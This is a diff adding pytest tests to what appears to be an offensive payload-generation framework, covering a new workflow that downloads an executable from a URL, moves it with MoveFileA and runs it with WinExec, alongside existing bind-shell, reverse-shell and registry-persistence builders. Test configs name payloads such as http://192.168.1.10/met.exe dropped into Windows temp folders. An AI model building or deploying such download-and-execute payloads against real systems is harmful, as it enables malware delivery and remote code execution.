@@ -28,6 +28,7 @@ from emitrion.workflow.reference import (
     IRMoveToUserdirTemplate,
     IRRegistryPersistenceTemplate,
     IRUrlDownloadTemplate,
+    IRUrlDownloadMoveExecTemplate,
     IRUrlDownloadToUserdirTemplate,
     WorkflowTemplate,
     build_bind_shell_workflow,
@@ -45,6 +46,7 @@ from emitrion.workflow.reference import (
     build_reverse_shell_workflow,
     build_run_command_workflow,
     build_url_download_to_userdir_workflow,
+    build_url_download_move_exec_workflow,
     build_url_download_workflow,
 )
 
@@ -2158,3 +2160,135 @@ class TestRegistryPersistenceEndToEnd:
         assert result.contract_md
         assert "RegOpenKeyExA" in result.contract_md
         assert "RegSetValueExA" in result.contract_md
+
+
+# ---------------------------------------------------------------------------
+# URL download + MoveFileA + execute workflow
+# ---------------------------------------------------------------------------
+
+
+class TestUrlDownloadMoveExecWorkflow:
+    def test_workflow_is_valid(self):
+        from emitrion.workflow.validator import validate
+        w = build_url_download_move_exec_workflow()
+        result = validate(w)
+        assert result.valid, result.errors
+
+    def test_workflow_has_expected_blocks(self):
+        w = build_url_download_move_exec_workflow()
+        names = {b.name for b in w.blocks}
+        assert "entry" in names
+        assert "move_phase" in names
+        assert "run_payload" in names
+        assert "success" in names
+        assert "fail" in names
+
+    def test_workflow_with_custom_params(self):
+        from emitrion.workflow.validator import validate
+        w = build_url_download_move_exec_workflow(
+            url="http://10.0.0.1/shell.exe",
+            staging_path=r"C:\Users\Public\shell.exe",
+            dst_path=r"C:\Windows\Temp\shell.exe",
+        )
+        result = validate(w)
+        assert result.valid, result.errors
+
+
+class TestUrlDownloadMoveExecTemplate:
+    def test_probe_slots_finds_apis(self):
+        tmpl = IRUrlDownloadMoveExecTemplate()
+        config = TemplateConfig(
+            url="http://10.0.0.1/p.exe",
+            src_path=r"C:\Users\Public\p.exe",
+            dst_path=r"C:\Temp\p.exe",
+        )
+        slots = tmpl.probe_slots(config)
+        assert "URLDownloadToFileA" in slots
+        assert "LoadLibraryA" in slots
+        assert "MoveFileA" in slots
+        assert "WinExec" in slots
+
+    def test_probe_slots_finds_strings(self):
+        tmpl = IRUrlDownloadMoveExecTemplate()
+        config = TemplateConfig(
+            url="http://10.0.0.1/p.exe",
+            src_path=r"C:\Users\Public\p.exe",
+            dst_path=r"C:\Temp\p.exe",
+        )
+        slots = tmpl.probe_slots(config)
+        assert "urlmon_dll" in slots
+        assert "url" in slots
+        assert "staging_path" in slots
+        assert "dst_path" in slots
+
+    def test_cheatsheet(self):
+        tmpl = IRUrlDownloadMoveExecTemplate()
+        config = TemplateConfig(
+            url="http://10.0.0.1/p.exe",
+            src_path=r"C:\Public\p.exe",
+            dst_path=r"C:\Temp\p.exe",
+        )
+        sheet = tmpl.cheatsheet(config)
+        labels = [s[0] for s in sheet]
+        assert "Download URL" in labels
+        assert "Staging path (URLDownloadToFileA)" in labels
+        assert "Final path (MoveFileA + WinExec)" in labels
+
+
+class TestUrlDownloadMoveExecLowering:
+    @pytest.fixture
+    def lowered_asm(self, manifest_dir):
+        from emitrion.build import build
+        config = TemplateConfig(
+            url="http://192.168.1.10/met.exe",
+            src_path=r"C:\Users\Public\met.exe",
+            dst_path=r"C:\Windows\Temp\met.exe",
+        )
+        result = build(
+            str(manifest_dir / "url_download_move_exec.yaml"),
+            template_name="ir_url_download_move_exec",
+            config=config,
+            out_dir="/dev/null",
+            assemble=False,
+        )
+        return result.asm
+
+    def test_contains_workflow_labels(self, lowered_asm):
+        assert "wf_entry:" in lowered_asm
+        assert "wf_move_phase:" in lowered_asm
+        assert "wf_run_payload:" in lowered_asm
+
+    def test_contains_url_download_call(self, lowered_asm):
+        assert "URLDownloadToFileA" in lowered_asm
+
+    def test_contains_movefile(self, lowered_asm):
+        assert "MoveFileA" in lowered_asm
+
+    def test_contains_loadlibrary(self, lowered_asm):
+        assert "LoadLibraryA" in lowered_asm
+
+    def test_contains_winexec(self, lowered_asm):
+        assert "WinExec" in lowered_asm
+
+
+class TestUrlDownloadMoveExecEndToEnd:
+    def test_build_produces_assembly(self, manifest_dir, tmp_path):
+        from emitrion.build import build
+        config = TemplateConfig(
+            url="http://192.168.1.10/met.exe",
+            src_path=r"C:\Users\Public\met.exe",
+            dst_path=r"C:\Windows\Temp\met.exe",
+        )
+        result = build(
+            str(manifest_dir / "url_download_move_exec.yaml"),
+            template_name="ir_url_download_move_exec",
+            config=config,
+            out_dir=str(tmp_path),
+            assemble=False,
+        )
+        assert result.asm
+        assert "main:" in result.asm
+        assert result.contract_md
+        assert "URLDownloadToFileA" in result.contract_md
+        assert "MoveFileA" in result.contract_md
+        assert "WinExec" in result.contract_md
